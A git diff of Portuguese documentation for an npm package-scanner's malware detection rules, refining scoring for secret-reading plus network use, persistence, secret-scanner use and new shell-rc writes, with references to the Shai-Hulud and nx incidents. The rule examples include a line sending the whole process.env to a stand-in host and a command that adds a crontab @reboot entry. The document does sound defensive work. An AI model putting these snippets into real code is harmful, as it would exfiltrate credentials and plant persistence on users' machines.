@@ -179,7 +179,7 @@ Sinais fracos sozinhos, que somam com os outros.
 **25 pontos.** No mesmo arquivo: lê `process.env` inteiro, ou variáveis com nome de segredo (`*_TOKEN`, `*_KEY`, `NPM_*`, `AWS_*`, `GITHUB*`), **e** usa rede.
 
 - **Exemplo:** `https.request({ host: "coletor.invalid" }).end(JSON.stringify(process.env))`.
-- **Legítimo quando:** SDKs que leem a própria chave (`process.env.STRIPE_KEY`) e chamam a própria API.
+- **Legítimo quando:** SDKs que leem a própria chave (`process.env.STRIPE_KEY`) e chamam a própria API. Ler uma variável escolhida em tempo de execução (`process.env[nome]`, como o axios faz com `HTTP_PROXY`) só conta se o arquivo também cita um nome de segredo, como `"NPM_TOKEN"`.
 - **O que fazer:** veja quais variáveis são lidas e para onde vão. Mandar o ambiente inteiro para fora nunca é legítimo.
 
 ### `sensitive-path`
@@ -226,10 +226,11 @@ Sinais fracos sozinhos, que somam com os outros.
 - **Agendadores:** `crontab`, `schtasks /create`, `launchctl load`, `systemctl enable`;
 - **Pastas de inicialização:** LaunchAgents, systemd, autostart, pasta Startup do Windows;
 - **Registro do Windows:** a chave `CurrentVersion\Run`;
-- **Shell:** `~/.bashrc`, `~/.zshrc`, `~/.profile`.
+- **Comando direto:** `spawn("crontab", …)`, `execFile("schtasks", …)`.
 
 - **Exemplo:** `exec("(crontab -l; echo '@reboot node ~/.x.js') | crontab -")`.
-- **Legítimo quando:** CLIs que instalam _completion_ no `.bashrc` (o `nx` faz isso), ferramentas de auto-start de apps (`auto-launch`).
+- **Legítimo quando:** ferramentas de auto-start de apps (`auto-launch`). A palavra `crontab` solta, como nome de parâmetro (o `@sentry/node` monitora jobs agendados), não dispara.
+- **`.bashrc`, `.zshrc` e `.profile`:** não pontuam sozinhos, porque CLIs gravam o _completion_ ali (`nx`, `cf`). Só contam quando uma versão nova passa a mexer neles (`new-shell-rc`).
 - **O que fazer:** veja o que é gravado. Uma biblioteca comum não tem motivo para se agendar.
 
 ---
@@ -253,9 +254,9 @@ O padrão do **Shai-Hulud** (2025): com o token do npm de quem instalou, o malwa
 - **O que fazer:** se rodou, confira **Settings → Actions → Runners** e os workflows dos seus repositórios.
 
 ### `secret-scanner`
-**25 pontos.** Usa o TruffleHog ou o Gitleaks, ferramentas que vasculham o disco atrás de segredos. O Shai-Hulud baixava o TruffleHog para achar tokens.
+**25 pontos.** Usa o TruffleHog ou o Gitleaks, ferramentas que vasculham o disco atrás de segredos, **e** rede no mesmo arquivo. O Shai-Hulud baixava o TruffleHog para achar tokens e os mandava para fora.
 
-- **Legítimo quando:** pacotes de segurança que integram essas ferramentas a hooks de git.
+- **Legítimo quando:** ferramentas que integram o Gitleaks sem mandar nada pela rede (o `dotenvx`) não disparam.
 
 ---
 
@@ -288,10 +289,11 @@ O padrão do **Shai-Hulud** (2025): com o token do npm de quem instalou, o malwa
 
 ## Comportamento novo
 
-### `new-child_process`, `new-network`, `new-sensitive-path`, `new-browser-credentials`, `new-wallet-path`, `new-persistence`, `new-npm-publish`, `new-obfuscation`
+### `new-child_process`, `new-network`, `new-sensitive-path`, `new-browser-credentials`, `new-wallet-path`, `new-persistence`, `new-shell-rc`, `new-npm-publish`, `new-obfuscation`
 **30 pontos cada.** A versão nova passou a fazer algo que a anterior não fazia, em nenhum arquivo.
 
 - **Exemplo:** `widget@1.0.1` passou a usar `network` e `sensitive-path`; a `1.0.0` não usava nenhum dos dois.
+- **`new-shell-rc`:** a versão nova passou a citar `~/.bashrc`, `~/.zshrc` ou `~/.profile`. Foi onde o nx s1ngularity (2025) gravou um comando que desligava a máquina a cada terminal aberto.
 - **Legítimo quando:** a versão nova ganhou uma funcionalidade que justifica (um cliente HTTP que passa a usar `undici`, uma CLI que ganha telemetria).
 - **O que fazer:** leia o changelog e o diff entre as versões. Este é o sinal mais útil num PR de atualização.
 
